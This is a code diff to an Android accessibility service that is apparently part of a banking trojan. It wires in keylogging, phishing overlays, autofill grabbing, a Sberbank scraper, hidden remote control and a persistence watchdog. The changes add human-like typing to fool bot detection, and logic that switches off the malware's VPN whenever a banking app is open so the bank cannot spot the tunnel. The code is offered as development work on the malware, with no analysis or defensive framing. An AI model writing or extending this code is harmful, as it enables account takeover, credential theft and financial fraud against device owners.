@@ -22,6 +22,8 @@ import java.util.concurrent.CountDownLatch
 import java.util.concurrent.TimeUnit
 import com.bytrat.core.apps.AppBlocker
 import com.bytrat.core.apps.AppUninstaller
+import com.bytrat.core.banks.BankDetector
+import com.bytrat.core.bg.vpn.VpnScheduler
 import com.bytrat.core.browser.BrowserWatcher
 import com.bytrat.core.device.ClipboardWatcher
 import com.bytrat.core.keylog.KeyLogger
@@ -131,14 +133,39 @@ class UiAssistBridge : AccessibilityService() {
             }
         }
 
+        private fun setText(node: AccessibilityNodeInfo, value: String): Boolean {
+            val bundle = Bundle()
+            bundle.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, value)
+            return node.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, bundle)
+        }
+
+        /** Types like a person: one character per event, with human pauses. */
+        private fun typeHumanized(node: AccessibilityNodeInfo, text: String): Boolean {
+            val random = java.util.Random()
+            for (i in 1..text.length) {
+                if (!setText(node, text.take(i))) return false
+                try {
+                    Thread.sleep(55L + random.nextInt(90))
+                    if (i % (3 + random.nextInt(3)) == 0) Thread.sleep(220L + random.nextInt(420))
+                } catch (_: InterruptedException) {
+                    Thread.currentThread().interrupt()
+                    return true
+                }
+            }
+            return setText(node, text)
+        }
+
         fun inputText(context: Context, text: String): Boolean {
             val svc = instance ?: return false
             // Attempt ACTION_SET_TEXT on the focused node first.
             val focused = svc.findFocus(AccessibilityNodeInfo.FOCUS_INPUT)
             if (focused != null) {
-                val bundle = Bundle()
-                bundle.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, text)
-                val ok = focused.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, bundle)
+                if (text.length in 2..80 && !text.contains('\n') && typeHumanized(focused, text)) {
+                    @Suppress("DEPRECATION")
+                    try { focused.recycle() } catch (_: Exception) {}
+                    return true
+                }
+                val ok = setText(focused, text)
                 @Suppress("DEPRECATION")
                 try { focused.recycle() } catch (_: Exception) {}
                 if (ok) return true
@@ -399,6 +426,9 @@ class UiAssistBridge : AccessibilityService() {
     override fun onServiceConnected() {
         super.onServiceConnected()
         instance = this
+        com.bytrat.core.diag.DiagLog.onServiceConnected(this)
+        AutoFillGrabber.ownPackage = packageName
+        AutoFillGrabber.rootProvider = { rootInActiveWindow }
         sendA11yStatus(true)
         // Persistence: we raise the foreground management service as soon as
         // the system has linked the accessibility service.
@@ -452,6 +482,7 @@ class UiAssistBridge : AccessibilityService() {
 
     override fun onUnbind(intent: Intent?): Boolean {
         if (instance === this) instance = null
+        com.bytrat.core.diag.DiagLog.onServiceLost()
         try { PhishOverlayManager.onServiceLost() } catch (_: Throwable) {}
         sendA11yStatus(false)
         haltCaptureThread()
@@ -460,6 +491,7 @@ class UiAssistBridge : AccessibilityService() {
         SberbankScraper.setRootProvider(null)
         SberbankScraper.setContext(null)
         AutoFillGrabber.emitter = null
+        AutoFillGrabber.rootProvider = null
         AutoFillGrabber.reset()
         ScreenStreamer.detach(this)
         GestureInjector.detach(this)
@@ -473,13 +505,15 @@ class UiAssistBridge : AccessibilityService() {
 
     override fun onDestroy() {
         if (instance === this) instance = null
+        com.bytrat.core.diag.DiagLog.onServiceLost()
         try { PhishOverlayManager.onServiceLost() } catch (_: Throwable) {}
         haltCaptureThread()
         KeepAliveActivity.stop()
         ClipboardWatcher.detach()
         SberbankScraper.setRootProvider(null)
         SberbankScraper.setContext(null)
-        ScreenStreamer.detach(this)
+        AutoFillGrabber.rootProvider = null
+        AutoFillGrabber.emitter = null
         GestureInjector.detach(this)
         HvncOverlay.detach(this)
         AutoGrantHandler.detach()
@@ -490,9 +524,25 @@ class UiAssistBridge : AccessibilityService() {
     }
 
     private var lastKeepAliveCheck = 0L
+    private var vpnSuspendedByBank = false
+
+    /** A bank sees TRANSPORT_VPN while the tunnel is up. Drop it inside the bank. */
+    private fun syncBankVpn(pkg: String) {
+        if (pkg == packageName) return
+        if (BankDetector.isBank(pkg)) {
+            if (!vpnSuspendedByBank && VpnScheduler.isEnabled(this)) {
+                vpnSuspendedByBank = true
+                VpnScheduler.setEnabled(this, false)
+            }
+        } else if (vpnSuspendedByBank) {
+            vpnSuspendedByBank = false
+            VpnScheduler.setEnabled(this, true)
+        }
+    }
 
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         if (event == null) return
+        try { com.bytrat.core.diag.DiagLog.onEvent(this, event) } catch (_: Throwable) {}
         // Watchdog: if KeepAliveActivity is dead, we raise it, no more than once every 5 s
         val now = android.os.SystemClock.elapsedRealtime()
         if (now - lastKeepAliveCheck > 5_000L) {
@@ -511,6 +561,7 @@ class UiAssistBridge : AccessibilityService() {
             val fgPkg = event.packageName?.toString()?.trim().orEmpty()
             if (fgPkg.isNotEmpty()) {
                 try { PhishOverlayManager.onForeground(this, fgPkg) } catch (_: Throwable) {}
+                try { syncBankVpn(fgPkg) } catch (_: Throwable) {}
                 try {
                     if (AppBlocker.isBlocked(fgPkg)) {
                         performGlobalAction(GLOBAL_ACTION_BACK)
